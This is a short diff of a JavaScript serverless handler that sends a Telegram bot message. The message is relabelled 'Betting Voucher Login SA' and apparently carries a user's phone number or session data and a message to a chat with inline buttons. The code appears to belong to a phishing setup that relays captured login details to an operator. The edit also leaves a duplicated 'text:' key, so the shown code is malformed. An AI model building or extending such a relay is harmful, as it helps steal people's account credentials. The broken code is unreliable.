@@ -36,9 +36,9 @@ module.exports = async (req, res) => {
         body: JSON.stringify({
   chat_id: chatId,
   text:
-  `📱 Hanton project 🇿🇦\n` +
-  `👤 User Session: ${phone}\n` +
-  `💬 Message: ${message}`,
+  text:
+  `📱 Betting Voucher Login SA🇿🇦\n` +
+  `${text}`,
   reply_markup: {
     inline_keyboard: [
       [
